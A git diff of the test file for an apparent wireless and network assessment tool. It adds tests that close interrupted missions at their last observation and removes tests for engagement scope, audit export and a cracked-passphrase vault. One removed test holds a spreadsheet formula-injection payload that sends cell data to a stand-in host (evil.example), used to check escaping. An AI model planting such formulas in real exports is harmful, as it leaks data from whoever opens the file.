@@ -28,6 +28,7 @@ import { migrationFiles } from './stubs/plugin-sql-sqlite.mjs';
 import {
   createMission,
   completeMission,
+  closeInterruptedMissions,
   markMissionSimulated,
   logGps,
   logAccessPoint,
@@ -45,21 +46,6 @@ import {
   setFindingStatus,
   createBaseline,
   compareToBaseline,
-  createScope,
-  activateScope,
-  deactivateAllScopes,
-  deleteScope,
-  getActiveScope,
-  getScopeTargets,
-  addTarget,
-  removeTarget,
-  buildScopePayload,
-  recordAuditEvent,
-  getAuditLog,
-  getAuditLogForScope,
-  getAuditCount,
-  getAuditSummary,
-  exportAuditTrailCsv,
   createSession,
   completeSession,
   saveHost,
@@ -78,30 +64,6 @@ import {
   recordExport,
   getExportProvenance,
   markImported,
-  saveCrackingRecord,
-  getCrackingHistory,
-  deleteCrackingRecord,
-  revealCrackedPassword,
-  countUnprotectedCrackedPasswords,
-  sealLegacyCrackingHistory,
-  createVault,
-  openVault,
-  saveCredential,
-  getCredentialsForArchive,
-  recordEvidence,
-  getEvidence,
-  getAllEvidenceForVerification,
-  recordClient,
-  getClients,
-  getClientsForBssid,
-  getVaultStatus,
-  sealLegacyCredentials,
-  isUnlocked,
-  lockVault,
-  VaultLockedError,
-  pushScopeToEngine,
-  requestScopeStatus,
-  engineIPC,
   getDb,
 } from '../.test-build/db.mjs';
 
@@ -190,11 +152,11 @@ test('every migration in the repository applies to a fresh database', async () =
   // already shipped is fatal at startup. This at least proves they all still
   // apply, and that a new one has not been written against a schema that does
   // not exist.
-  // 18 since `018_missing_query_indexes.sql`. This number is deliberately hard-coded:
-  // sqlx checksums each migration over its whole file text, so a *new* file is safe
-  // and an edit to a shipped one is fatal at startup — bumping this is the moment to
-  // confirm which of the two happened.
-  assert.equal(migrationFiles().length, 19);
+  // 21 since `021_mission_end_reason.sql`. This number is deliberately
+  // hard-coded: sqlx checksums each migration over its whole file text, so a *new*
+  // file is safe and an edit to a shipped one is fatal at startup — bumping this is
+  // the moment to confirm which of the two happened.
+  assert.equal(migrationFiles().length, 21);
   const tables = await raw().select(
     "SELECT name FROM sqlite_master WHERE type='table' AND name NOT LIKE 'sqlite_%' ORDER BY name"
   );
@@ -202,6 +164,22 @@ test('every migration in the repository applies to a fresh database', async () =
                           'evidence_files', 'mission_coverage', 'assessment_baselines']) {
     assert.ok(tables.some(t => t.name === expected), `${expected} is missing`);
   }
+  // 020 removed the tables that held recovered secrets and device histories.
+  for (const gone of ['credentials', 'cracking_history', 'vault_meta', 'clients']) {
+    assert.ok(!tables.some(t => t.name === gone), `${gone} should have been dropped`);
+  }
+});
+
+test('a host and its ports are written together or not at all', async () => {
+  // One failing port insert must roll back the host as well; a host stored with
+  // half its ports reads as a host that had fewer services open.
+  await createSession('S-TX', '10.8.0.0/24', 'QUICK', 'eth0');
+  await assert.rejects(() => saveHost('S-TX', {
+    ip: '10.8.0.5', hostname: 'h', os: 'Linux', isGateway: false,
+    open_ports: [{ port: 22, service: 'ssh' }, { port: null, service: 'broken' }],
+  }));
+  const hosts = await raw().select("SELECT id FROM intrusion_hosts WHERE session_id = 'S-TX'");
+  assert.equal(hosts.length, 0, 'the host survived a failed transaction');
 });
 
 test('foreign keys are on, so ON DELETE CASCADE in the migrations means something', async () => {
@@ -233,9 +211,57 @@ test("datetime('now') is quoted so it survives a build with SQLITE_DQS=0", async
 test('completing a mission stamps an end time', async () => {
   const id = await createMission('M');
   await completeMission(id);
-  const [row] = await raw().select('SELECT status, end_time FROM missions WHERE id = $1', [id]);
+  const [row] = await raw().select('SELECT status, end_time, end_reason FROM missions WHERE id = $1', [id]);
   assert.equal(row.status, 'COMPLETED');
   assert.ok(row.end_time);
+  assert.equal(row.end_reason, 'OPERATOR');
+});
+
+test('a mission left ACTIVE is closed at its last observation, not at "now"', async () => {
+  /*
+    13 of 29 missions on the database this was found on were still ACTIVE, going
+    back months: the app closed mid-survey, or a start that failed. Closing them
+    at "now" would claim each survey ran until the app was next opened.
+  */
+  const db = raw();
+  const withScans = await createMission('SCANS');
+  const withGps = await createMission('GPS-LATER');
+  const empty = await createMission('NOTHING');
+  const finished = await createMission('DONE');
+  await completeMission(finished);
+  const [{ end_time: finishedEnd }] = await db.select('SELECT end_time FROM missions WHERE id = $1', [finished]);
+
+  await db.execute("UPDATE missions SET start_time = '2026-05-06 01:00:00' WHERE id IN ($1, $2, $3)", [withScans, withGps, empty]);
+  await db.execute("INSERT INTO access_points (bssid, ssid, encryption) VALUES ('AA:00:00:00:00:01', 'X', 'WPA2')");
+  for (const [m, t] of [[withScans, '2026-05-06 01:10:00'], [withScans, '2026-05-06 01:42:00'], [withGps, '2026-05-06 01:20:00']]) {
+    await db.execute('INSERT INTO scan_logs (mission_id, bssid, rssi, timestamp) VALUES ($1, $2, -60, $3)', [m, 'AA:00:00:00:00:01', t]);
+  }
+  await db.execute("INSERT INTO gps_logs (mission_id, latitude, longitude, timestamp) VALUES ($1, 13.7, 100.5, '2026-05-06 01:55:00')", [withGps]);
+
+  const closed = await closeInterruptedMissions();
+  assert.equal(closed, 3);
+
+  const rows = Object.fromEntries((await db.select(
+    'SELECT id, status, end_time, end_reason FROM missions WHERE id IN ($1, $2, $3, $4)', [withScans, withGps, empty, finished],
+  )).map(r => [r.id, r]));
+  assert.deepEqual([rows[withScans].status, rows[withScans].end_reason, rows[withScans].end_time],
+                   ['COMPLETED', 'INTERRUPTED', '2026-05-06 01:42:00']);
+  assert.equal(rows[withGps].end_time, '2026-05-06 01:55:00', 'the later of the scan log and the GPS track');
+  assert.equal(rows[empty].end_time, '2026-05-06 01:00:00', 'nothing recorded: it ended where it started');
+  assert.equal(rows[finished].end_reason, 'OPERATOR', 'a mission ended properly is not touched');
+  assert.equal(rows[finished].end_time, finishedEnd);
+
+  assert.equal(await closeInterruptedMissions(), 0, 'and running it again changes nothing');
+});
+
+test('an interrupted mission says so in its coverage', async () => {
+  const id = await createMission('CUT-SHORT');
+  await raw().execute("UPDATE missions SET start_time = '2026-05-06 01:00:00' WHERE id = $1", [id]);
+  await raw().execute("INSERT INTO gps_logs (mission_id, latitude, longitude, timestamp) VALUES ($1, 13.7, 100.5, '2026-05-06 01:30:00')", [id]);
+  await closeInterruptedMissions();
+  const coverage = await computeAndStoreCoverage(id);
+  assert.equal(coverage.duration_seconds, 1800, 'thirty minutes, to the last observation');
+  assert.match(coverage.notes ?? '', /never ended with END MISSION/);
 });
 
 test('a mission can be flagged simulated after the fact', async () => {
@@ -784,303 +810,6 @@ test('a simulated finding cannot be made to look real, but a real one wins', asy
   assert.equal(row.is_simulated, 0, 'a simulated sighting must not re-flag a real finding');
 });
 
-// ── Engagement scope ────────────────────────────────────────────────────────
-//
-// This is the record that the work stayed inside its authorization, and the
-// report prints it. Everything here is about that claim being true.
-
-const scopeInput = (over = {}) => ({
-  engagement_name: 'ACME Q3',
-  authorized_by: 'CISO',
-  operator: 'operator-a',
-  reference: 'PO-1234',
-  targets: [{ kind: 'CIDR', value: '10.0.0.0/24' }],
-  ...over,
-});
-
-test('a new scope is created inactive', async () => {
-  // Creating a scope must not authorise anything by itself. The operator
-  // activates it deliberately, and only then does the engine leave its
-  // deny-everything default.
-  const id = await createScope(scopeInput());
-  const [row] = await raw().select('SELECT is_active FROM engagement_scope WHERE id = $1', [id]);
-  assert.equal(row.is_active, 0);
-  assert.equal(await getActiveScope(), null);
-});
-
-test('an allowlist engagement with no targets is refused', async () => {
-  // An empty allowlist authorises nothing, so it is either a mistake or a
-  // request for unrestricted mode written the wrong way. Neither should be
-  // stored as a scope.
-  await assert.rejects(() => createScope(scopeInput({ targets: [] })), /at least one target/);
-  const [row] = await raw().select('SELECT count(*) n FROM engagement_scope');
-  assert.equal(row.n, 0);
-});
-
-test('unrestricted mode cannot be stored without a typed acknowledgement', async () => {
-  await assert.rejects(
-    () => createScope(scopeInput({ mode: 'UNRESTRICTED', targets: [] })),
-    /typed acknowledgement/
-  );
-});
-
-test('unrestricted mode with an acknowledgement needs no targets', async () => {
-  const id = await createScope(scopeInput({
-    mode: 'UNRESTRICTED', unrestricted_ack: 'I CONFIRM', targets: [],
-  }));
-  const [row] = await raw().select('SELECT mode, unrestricted_ack FROM engagement_scope WHERE id = $1', [id]);
-  assert.equal(row.mode, 'UNRESTRICTED');
-  assert.equal(row.unrestricted_ack, 'I CONFIRM');
-});
-
-test('an unrecognised mode falls back to the allowlist, not to unrestricted', async () => {
-  const id = await createScope(scopeInput({ mode: 'ANYTHING_GOES' }));
-  const [row] = await raw().select('SELECT mode FROM engagement_scope WHERE id = $1', [id]);
-  assert.equal(row.mode, 'ALLOWLIST', 'a value this code does not recognise must fail closed');
-});
-
-test('exactly one scope can be active at a time', async () => {
-  const a = await createScope(scopeInput({ engagement_name: 'A' }));
-  const b = await createScope(scopeInput({ engagement_name: 'B' }));
-  await activateScope(a);
-  await activateScope(b);
-  const rows = await raw().select('SELECT id FROM engagement_scope WHERE is_active = 1');
-  // Two active scopes would make "which authorization covered this command?"
-  // unanswerable, which is the one question the audit trail exists to answer.
-  assert.deepEqual(rows.map(r => r.id), [b]);
-});
-
-test('target values are trimmed so a stray space cannot silently miss', async () => {
-  const id = await createScope(scopeInput({ targets: [{ kind: 'BSSID', value: '  AA:BB:CC:DD:EE:FF  ' }] }));
-  const targets = await getScopeTargets(id);
-  assert.equal(targets[0].value, 'AA:BB:CC:DD:EE:FF');
-});
-
-test('the schema refuses a target kind the engine cannot interpret', async () => {
-  // A CHECK constraint, not application code, because a kind the engine does
-  // not understand is a target that silently matches nothing.
-  const id = await createScope(scopeInput());
-  await assert.rejects(() => addTarget(id, { kind: 'HOSTNAME', value: 'srv1' }));
-});
-
-test('targets can be added and removed from a live scope', async () => {
-  const id = await createScope(scopeInput());
-  await addTarget(id, { kind: 'IP', value: '10.0.0.7', note: 'jump box' });
-  let targets = await getScopeTargets(id);
-  assert.equal(targets.length, 2);
-  const ip = targets.find(t => t.kind === 'IP');
-  assert.equal(ip.note, 'jump box');
-  await removeTarget(ip.id);
-  targets = await getScopeTargets(id);
-  assert.deepEqual(targets.map(t => t.kind), ['CIDR']);
-});
-
-test('deleting a scope takes its targets with it', async () => {
-  const id = await createScope(scopeInput());
-  await deleteScope(id);
-  const [row] = await raw().select('SELECT count(*) n FROM engagement_targets WHERE scope_id = $1', [id]);
-  assert.equal(row.n, 0);
-});
-
-test('deleting a scope does not erase its audit trail', async () => {
-  // An audit trail that can be removed by deleting the thing it audits is not
-  // an audit trail. `audit_log.scope_id` deliberately has no foreign key, and
-  // `engagement_name` is denormalised onto every row so the record stays
-  // readable afterwards.
-  const id = await createScope(scopeInput());
-  await recordAuditEvent({
-    scope_id: id, engagement_name: 'ACME Q3', command: 'start_strike',
-    target: 'AA:BB:CC:DD:EE:FF', decision: 'BLOCKED', reason: 'out of scope',
-  });
-  await deleteScope(id);
-  const rows = await getAuditLog();
-  assert.equal(rows.length, 1);
-  assert.equal(rows[0].engagement_name, 'ACME Q3');
-  assert.equal(rows[0].decision, 'BLOCKED');
-});
-
-// ── The payload handed to the engine ────────────────────────────────────────
-
-test('with no active scope the engine is sent a cleared payload', async () => {
-  // Not "no payload": leaving a stale scope loaded in the engine is the failure
-  // mode this exists to prevent. An empty allowlist denies everything.
-  await createScope(scopeInput());
-  const payload = await buildScopePayload('operator-now');
-  assert.equal(payload.scope_id, null);
-  assert.equal(payload.mode, 'ALLOWLIST');
-  assert.deepEqual(payload.targets, []);
-  assert.equal(payload.operator, 'operator-now');
-});
-
-test('the active scope is sent with its targets', async () => {
-  const id = await createScope(scopeInput({
-    targets: [{ kind: 'CIDR', value: '10.0.0.0/24' }, { kind: 'SSID', value: 'ACME-CORP' }],
-  }));
-  await activateScope(id);
-  const payload = await buildScopePayload();
-  assert.equal(payload.scope_id, id);
-  assert.equal(payload.authorized_by, 'CISO');
-  assert.deepEqual(
-    payload.targets.map(t => `${t.kind}:${t.value}`).sort(),
-    ['CIDR:10.0.0.0/24', 'SSID:ACME-CORP']
-  );
-});
-
-test('the person at the keyboard is preferred over the recorded operator', async () => {
-  const id = await createScope(scopeInput({ operator: 'recorded' }));
-  await activateScope(id);
-  assert.equal((await buildScopePayload('at-the-keyboard')).operator, 'at-the-keyboard');
-  assert.equal((await buildScopePayload()).operator, 'recorded');
-});
-
-test('deactivating every scope returns the engine to denying everything', async () => {
-  const id = await createScope(scopeInput());
-  await activateScope(id);
-  await deactivateAllScopes();
-  assert.equal(await getActiveScope(), null);
-  assert.deepEqual((await buildScopePayload()).targets, []);
-});
-
-// ── Audit trail ─────────────────────────────────────────────────────────────
-
-test('an audit decision that is not BLOCKED is recorded as ALLOWED, never as blank', async () => {
-  // The column is CHECK-constrained to the two values, so a malformed payload
-  // would otherwise throw and the event would be lost — and a lost audit row is
-  // worse than a coarse one.
-  await recordAuditEvent({ command: 'start_scan', decision: 'BLOCKED' });
-  await recordAuditEvent({ command: 'start_scan', decision: 'ALLOWED' });
-  await recordAuditEvent({ command: 'start_scan' });
-  await recordAuditEvent({ command: 'start_scan', decision: 'SOMETHING_ELSE' });
-  const summary = await getAuditSummary();
-  assert.deepEqual(summary, { allowed: 3, blocked: 1 });
-});
-
-test('an event with no command is recorded as unknown rather than dropped', async () => {
-  await recordAuditEvent({ decision: 'ALLOWED' });
-  const [row] = await getAuditLog();
-  assert.equal(row.command, 'unknown');
-});
-
-test('the audit count reports the real total behind a truncated table', async () => {
-  const id = await createScope(scopeInput());
-  for (let i = 0; i < 5; i++) {
-    await recordAuditEvent({ scope_id: id, command: 'start_vuln_scan', decision: 'ALLOWED' });
-  }
-  await recordAuditEvent({ scope_id: 999, command: 'start_strike', decision: 'BLOCKED' });
-  assert.equal(await getAuditCount(), 6);
-  assert.equal(await getAuditCount(id), 5);
-});
-
-test('an audit count for scope zero is not an audit count for everything', async () => {
-  // `scopeId ? ... : ...` treated 0 as "no scope given", so a caller asking
-  // about one engagement silently got the whole installation.
-  await recordAuditEvent({ scope_id: 0, command: 'a', decision: 'ALLOWED' });
-  await recordAuditEvent({ scope_id: 1, command: 'b', decision: 'ALLOWED' });
-  assert.equal(await getAuditCount(0), 1);
-  assert.equal(await getAuditCount(), 2);
-});
-
-test('a scope trail comes back oldest first, and only its own', async () => {
-  await recordAuditEvent({ scope_id: 1, ts: '2026-09-29T10:00:00Z', command: 'second', decision: 'ALLOWED' });
-  await recordAuditEvent({ scope_id: 1, ts: '2026-09-29T09:00:00Z', command: 'first', decision: 'ALLOWED' });
-  await recordAuditEvent({ scope_id: 2, ts: '2026-09-29T09:30:00Z', command: 'other', decision: 'ALLOWED' });
-  const rows = await getAuditLogForScope(1);
-  assert.deepEqual(rows.map(r => r.command), ['first', 'second']);
-});
-
-test('the audit log comes back newest first for the operator view', async () => {
-  await recordAuditEvent({ ts: '2026-09-29T09:00:00Z', command: 'older', decision: 'ALLOWED' });
-  await recordAuditEvent({ ts: '2026-09-29T10:00:00Z', command: 'newer', decision: 'ALLOWED' });
-  const rows = await getAuditLog();
-  assert.deepEqual(rows.map(r => r.command), ['newer', 'older']);
-});
-
-// ── The audit CSV export ────────────────────────────────────────────────────
-
-test('the audit export is not a delivery mechanism for a formula', async () => {
-  /*
-    `audit_log.target` holds SSIDs, and an SSID is chosen by whoever owns the
-    access point — including the one being investigated. This export is the file
-    handed to management.
-
-    The local escaper doubled quotes and stopped there, which fixes a malformed
-    file but not this: a spreadsheet strips the quotes and then evaluates what
-    is inside.
-  */
-  await recordAuditEvent({
-    command: 'start_strike',
-    target: '=HYPERLINK("http://evil.example/?x="&A1,"Click me")',
-    decision: 'BLOCKED',
-    reason: '@SUM(1+1)',
-    details: '+1+1',
-  });
-  const { csv, rows } = await exportAuditTrailCsv();
-  assert.equal(rows, 1);
-  assert.ok(!csv.includes('"=HYPERLINK'), csv);
-  assert.ok(csv.includes('"\'=HYPERLINK'), csv);
-  assert.ok(csv.includes('"\'@SUM(1+1)"'), csv);
-  assert.ok(csv.includes('"\'+1+1"'), csv);
-});
-
-test('a genuine negative number in the export stays a number', async () => {
-  // The same file legitimately carries RSSI and coordinates, so the guard must
-  // not quote-prefix every minus sign.
-  await recordAuditEvent({ command: 'scan', target: '-72', decision: 'ALLOWED' });
-  const { csv } = await exportAuditTrailCsv();
-  assert.ok(csv.includes('"-72"'), csv);
-  assert.ok(!csv.includes('"\'-72"'), csv);
-});
-
-test('a quote inside an audit value does not shift the following columns', async () => {
-  await recordAuditEvent({
-    command: 'start_capture', target: 'Guest "Free" WiFi', decision: 'ALLOWED', operator: 'nat',
-  });
-  const { csv } = await exportAuditTrailCsv();
-  const line = csv.trim().split('\r\n').at(-1);
-  // RFC 4180: one field, internal quotes doubled.
-  assert.ok(line.includes('"Guest ""Free"" WiFi"'), line);
-  assert.equal(line.split('","').length, 11, `expected 11 fields, got: ${line}`);
-});
-
-test('the export carries a BOM and CRLF line endings throughout', async () => {
-  await recordAuditEvent({ command: 'a', decision: 'ALLOWED' });
-  await recordAuditEvent({ command: 'b', decision: 'ALLOWED' });
-  const { csv } = await exportAuditTrailCsv();
-  assert.equal(csv[0], '﻿', 'without the BOM Excel mangles non-ASCII operator names');
-  // A file that mixes LF and CRLF is one some parsers read as a single row.
-  const withoutBom = csv.slice(1);
-  assert.ok(!/(?<!\r)\n/.test(withoutBom), 'a bare LF is present somewhere');
-});
-
-test('the export scoped to one engagement contains only that engagement', async () => {
-  await recordAuditEvent({ scope_id: 1, command: 'mine', decision: 'ALLOWED' });
-  await recordAuditEvent({ scope_id: 2, command: 'theirs', decision: 'ALLOWED' });
-  const { csv, rows } = await exportAuditTrailCsv(1);
-  assert.equal(rows, 1);
-  assert.ok(csv.includes('"mine"'));
-  assert.ok(!csv.includes('"theirs"'));
-});
-
-test('an empty trail exports a header rather than an empty file', async () => {
-  const { csv, rows } = await exportAuditTrailCsv();
-  assert.equal(rows, 0);
-  assert.ok(csv.includes('Timestamp,Engagement,Command'));
-});
-
-test('the export pages through more rows than one page holds', async () => {
-  // The page size is 1000 and the loop breaks on a short page; an off-by-one
-  // there silently truncates the trail the report points the reader at.
-  const statements = [];
-  for (let i = 0; i < 1205; i++) {
-    const secs = String(i % 60).padStart(2, '0');
-    statements.push(`INSERT INTO audit_log (ts, command, decision) VALUES ('2026-09-29T10:00:${secs}Z', 'cmd${i}', 'ALLOWED')`);
-  }
-  raw().raw.exec(statements.join(';\n'));
-  const { csv, rows } = await exportAuditTrailCsv();
-  assert.equal(rows, 1205);
-  assert.equal(csv.trim().split('\r\n').length, 1206, 'header plus every row');
-});
-
 // ── Intrusion sweeps ────────────────────────────────────────────────────────
 
 const host = (over = {}) => ({
@@ -1393,628 +1122,42 @@ test('clearing every report leaves the table empty', async () => {
   assert.deepEqual(await getAllReports(), []);
 });
 
-// ── Cracked WPA passphrases ─────────────────────────────────────────────────
-//
-// A recovered passphrase is a credential, and it belongs behind the same vault
-// as everything in `credentials`. It was not: `cracked_password` was written in
-// cleartext, shown in the Decryptor's history table, and untouched by sealing
-// the vault — so the vault banner could read "no unprotected rows" while every
-// cracked passphrase sat in the file. Migration 017 closes that.
-
-/**
- * The vault, created once for this file.
- *
- * 600,000 PBKDF2 iterations is the point of the KDF, not an accident, so it is
- * paid once. `createVault` leaves it unlocked and the key lives in module state
- * for the rest of the run.
- */
-let vaultReady = false;
-async function ensureVault() {
-  if (!vaultReady) {
-    await createVault('a-long-engagement-passphrase');
-    vaultReady = true;
-  }
-  if (!isUnlocked()) {
-    // A test that locked it deliberately. Recreating is impossible by design,
-    // so this file's lock test restores the key itself.
-    throw new Error('the vault was left locked by an earlier test');
-  }
-}
-
-const crackRun = (over = {}) => ({
-  pcap_file: 'capture-01.pcap',
-  ssid: 'CORP-WIFI',
-  bssid: 'AA:BB:CC:DD:EE:01',
-  encryption: '22000',
-  wordlist: 'rockyou.txt',
-  mangling_keywords: null,
-  result: 'SUCCESS',
-  cracked_password: 'Summer2026!',
-  passwords_tested: 1_200_000,
-  passwords_total: 14_344_391,
-  duration_seconds: 630,
-  ...over,
-});
-
-const PASSPHRASE_RE = /Summer2026!/;
-
-test('a recovered passphrase is never written in cleartext', async () => {
-  await ensureVault();
-  await saveCrackingRecord(crackRun());
-  const [row] = await raw().select('SELECT * FROM cracking_history');
-  assert.equal(row.cracked_password, null, 'the cleartext column must stay empty');
-  assert.ok(row.password_cipher, 'and the ciphertext must be there instead');
-  assert.ok(row.password_iv);
-  assert.equal(row.enc_version, 1);
-  // The plaintext must not have leaked into any other column on the way past.
-  assert.ok(!PASSPHRASE_RE.test(JSON.stringify(row)), JSON.stringify(row));
-});
-
-test('a passphrase round-trips through the vault', async () => {
-  await ensureVault();
-  await saveCrackingRecord(crackRun());
-  const [record] = await getCrackingHistory();
-  const revealed = await revealCrackedPassword(record);
-  assert.equal(revealed.password, 'Summer2026!');
-  assert.equal(revealed.reason, 'ok');
-});
-
-test('a run that cracked nothing is recordable with the vault locked', async () => {
-  /*
-    The negative result is the one this tool produces most often and it is a
-    finding: "this wordlist was exhausted against this handshake and did not
-    crack it". Refusing to record it because the vault happens to be locked
-    would lose that, and there is no secret in it to protect.
-  */
-  await ensureVault();
-  lockVault();
-  try {
-    await saveCrackingRecord(crackRun({ result: 'FAILED', cracked_password: null }));
-  } finally {
-    await openVault('a-long-engagement-passphrase');
-  }
-  const [record] = await getCrackingHistory();
-  assert.equal(record.result, 'FAILED');
-  assert.equal(record.enc_version, 1, 'nothing to protect is not the same as unprotected');
-  const revealed = await revealCrackedPassword(record);
-  assert.equal(revealed.reason, 'none');
-});
-
-test('a recovered passphrase is refused rather than stored in the clear', async () => {
-  // There is deliberately no cleartext fallback — storing it unprotected "just
-  // this once" is the behaviour the vault exists to remove. The Decryptor page
-  // turns this into a toast telling the operator the result is only in memory.
-  await ensureVault();
-  lockVault();
-  try {
-    await assert.rejects(() => saveCrackingRecord(crackRun()), VaultLockedError);
-    const [row] = await raw().select('SELECT count(*) n FROM cracking_history');
-    assert.equal(row.n, 0, 'and nothing half-written is left behind');
-  } finally {
-    await openVault('a-long-engagement-passphrase');
-  }
-});
-
-test('a locked vault withholds the passphrase rather than reporting none', async () => {
-  // "The run recovered nothing" and "the vault is locked" are opposite
-  // statements about the same network. Collapsing them into an empty cell would
-  // make a successful crack read as a failed one.
-  await ensureVault();
-  await saveCrackingRecord(crackRun());
-  const [record] = await getCrackingHistory();
-  lockVault();
-  try {
-    const revealed = await revealCrackedPassword(record);
-    assert.equal(revealed.password, null);
-    assert.equal(revealed.reason, 'locked');
-  } finally {
-    await openVault('a-long-engagement-passphrase');
-  }
-});
-
-test('ciphertext that does not authenticate is reported, not rendered as blank', async () => {
-  await ensureVault();
-  await saveCrackingRecord(crackRun());
-  raw().raw.exec("UPDATE cracking_history SET password_cipher = 'not-real-ciphertext'");
-  const [record] = await getCrackingHistory();
-  const revealed = await revealCrackedPassword(record);
-  assert.equal(revealed.password, null);
-  assert.equal(revealed.reason, 'undecryptable');
-});
-
-test('a row written before migration 017 still reads its cleartext', async () => {
-  // Existing installs keep their data. The column stays for exactly this.
-  await ensureVault();
-  raw().raw.exec(`INSERT INTO cracking_history
-    (pcap_file, wordlist, result, cracked_password, passwords_tested, passwords_total,
-     duration_seconds, enc_version)
-    VALUES ('legacy.pcap', 'rockyou.txt', 'SUCCESS', 'OldPassword1', 1, 2, 3, 0)`);
-  const [record] = await getCrackingHistory();
-  const revealed = await revealCrackedPassword(record);
-  assert.equal(revealed.password, 'OldPassword1');
-  assert.equal(revealed.reason, 'ok');
-});
-
-test('legacy cleartext rows are counted as unprotected', async () => {
-  await ensureVault();
-  raw().raw.exec(`INSERT INTO cracking_history
-    (pcap_file, wordlist, result, cracked_password, passwords_tested, passwords_total,
-     duration_seconds, enc_version)
-    VALUES ('legacy.pcap', 'rockyou.txt', 'SUCCESS', 'OldPassword1', 1, 2, 3, 0)`);
-  // A legacy run that cracked nothing has no secret and must not be counted.
-  raw().raw.exec(`INSERT INTO cracking_history
-    (pcap_file, wordlist, result, cracked_password, passwords_tested, passwords_total,
-     duration_seconds, enc_version)
-    VALUES ('legacy2.pcap', 'rockyou.txt', 'FAILED', NULL, 1, 2, 3, 0)`);
-  assert.equal(await countUnprotectedCrackedPasswords(), 1);
-});
-
-test('sealing migrates a legacy passphrase and leaves nothing in the column', async () => {
-  await ensureVault();
-  raw().raw.exec(`INSERT INTO cracking_history
-    (pcap_file, wordlist, result, cracked_password, passwords_tested, passwords_total,
-     duration_seconds, enc_version)
-    VALUES ('legacy.pcap', 'rockyou.txt', 'SUCCESS', 'OldPassword1', 1, 2, 3, 0)`);
-
-  const sealed = await sealLegacyCrackingHistory();
-  assert.equal(sealed, 1);
-  const [row] = await raw().select('SELECT * FROM cracking_history');
-  assert.equal(row.cracked_password, null);
-  assert.equal(row.enc_version, 1);
-  // And it is still readable through the vault — sealed, not lost.
-  const [record] = await getCrackingHistory();
-  assert.equal((await revealCrackedPassword(record)).password, 'OldPassword1');
-  assert.equal(await countUnprotectedCrackedPasswords(), 0);
-});
-
-test('sealing is idempotent', async () => {
-  await ensureVault();
-  raw().raw.exec(`INSERT INTO cracking_history
-    (pcap_file, wordlist, result, cracked_password, passwords_tested, passwords_total,
-     duration_seconds, enc_version)
-    VALUES ('legacy.pcap', 'rockyou.txt', 'SUCCESS', 'OldPassword1', 1, 2, 3, 0)`);
-  assert.equal(await sealLegacyCrackingHistory(), 1);
-  assert.equal(await sealLegacyCrackingHistory(), 0);
-});
-
-test('sealing with a locked vault is refused rather than marking rows sealed', async () => {
-  // Marking a row sealed without writing a ciphertext turns a recovered
-  // passphrase into "no password recorded" — losing the finding rather than
-  // protecting it.
-  await ensureVault();
-  raw().raw.exec(`INSERT INTO cracking_history
-    (pcap_file, wordlist, result, cracked_password, passwords_tested, passwords_total,
-     duration_seconds, enc_version)
-    VALUES ('legacy.pcap', 'rockyou.txt', 'SUCCESS', 'OldPassword1', 1, 2, 3, 0)`);
-  lockVault();
-  try {
-    await assert.rejects(() => sealLegacyCrackingHistory(), VaultLockedError);
-    const [row] = await raw().select('SELECT cracked_password, enc_version FROM cracking_history');
-    assert.equal(row.cracked_password, 'OldPassword1');
-    assert.equal(row.enc_version, 0);
-  } finally {
-    await openVault('a-long-engagement-passphrase');
-  }
-});
-
-test('the vault status counts unprotected secrets in both tables', async () => {
-  /*
-    This is the claim that was false. `unprotected` counted `credentials` only,
-    so an operator could seal the vault, watch the banner go green, and carry a
-    laptop off the engagement with every cracked passphrase in cleartext.
-  */
-  await ensureVault();
-  raw().raw.exec(`INSERT INTO credentials
-    (target_ip, port, service, username, password, enc_version)
-    VALUES ('10.0.0.5', 22, 'ssh', 'root', 'cleartext1', 0)`);
-  raw().raw.exec(`INSERT INTO cracking_history
-    (pcap_file, wordlist, result, cracked_password, passwords_tested, passwords_total,
-     duration_seconds, enc_version)
-    VALUES ('legacy.pcap', 'rockyou.txt', 'SUCCESS', 'OldPassword1', 1, 2, 3, 0)`);
-
-  const status = await getVaultStatus();
-  assert.equal(status.unprotectedCredentials, 1);
-  assert.equal(status.unprotectedCrackedPasswords, 1);
-  assert.equal(status.unprotected, 2, 'the banner has to describe the database, not one table');
-});
-
-test('sealing the vault seals both tables in one action', async () => {
-  // An operator clicking "seal the vault" is not choosing to protect one table.
-  await ensureVault();
-  raw().raw.exec(`INSERT INTO credentials
-    (target_ip, port, service, username, password, enc_version)
-    VALUES ('10.0.0.5', 22, 'ssh', 'root', 'cleartext1', 0)`);
-  raw().raw.exec(`INSERT INTO cracking_history
-    (pcap_file, wordlist, result, cracked_password, passwords_tested, passwords_total,
-     duration_seconds, enc_version)
-    VALUES ('legacy.pcap', 'rockyou.txt', 'SUCCESS', 'OldPassword1', 1, 2, 3, 0)`);
-
-  const sealed = await sealLegacyCredentials();
-  assert.equal(sealed, 2, 'one credential and one cracked passphrase');
-  const status = await getVaultStatus();
-  assert.equal(status.unprotected, 0);
-});
-
-test('history comes back newest first and deleting removes only that run', async () => {
-  await ensureVault();
-  await saveCrackingRecord(crackRun({ pcap_file: 'a.pcap', cracked_password: null, result: 'FAILED' }));
-  await saveCrackingRecord(crackRun({ pcap_file: 'b.pcap', cracked_password: null, result: 'FAILED' }));
-  const before = await getCrackingHistory();
-  assert.equal(before.length, 2);
-  await deleteCrackingRecord(before[0].id);
-  const after = await getCrackingHistory();
-  assert.equal(after.length, 1);
-  assert.notEqual(after[0].id, before[0].id);
-});
-
-test('a simulated run is flagged so it cannot be read as real hashcat output', async () => {
-  await ensureVault();
-  await saveCrackingRecord(crackRun({ cracked_password: null, result: 'ABORTED', is_simulated: 1 }));
-  const [record] = await getCrackingHistory();
-  assert.equal(record.is_simulated, 1);
-});
-
-// ── Pushing the scope to the engine ─────────────────────────────────────────
-//
-// The engine keeps its own copy of the allowlist and refuses offensive commands
-// against anything outside it. Two properties of this handoff decide whether
-// that gate means anything, and both are about what happens when things go
-// wrong rather than when they go right.
-
-/** Replace `engineIPC.send` for one call and record what was sent. */
-async function withSendStub(impl, fn) {
-  const original = engineIPC.send;
-  const sent = [];
-  engineIPC.send = async (cmd, payload) => {
-    sent.push({ cmd, payload });
-    return impl ? impl(cmd, payload) : undefined;
-  };
-  try {
-    return { result: await fn(), sent };
-  } finally {
-    engineIPC.send = original;
-  }
-}
-
-test('with no active scope the engine is sent a cleared allowlist, not nothing', async () => {
-  /*
-    Skipping the send would leave whatever the engine already had in force —
-    which, after switching engagements, is the previous client's allowlist. An
-    empty allowlist denies everything, so sending it is the fail-closed move and
-    saying nothing is not.
-  */
-  await createScope(scopeInput());   // exists but never activated
-  const { result, sent } = await withSendStub(null, () => pushScopeToEngine('nat'));
-  assert.equal(sent.length, 1);
-  assert.equal(sent[0].cmd, 'set_scope');
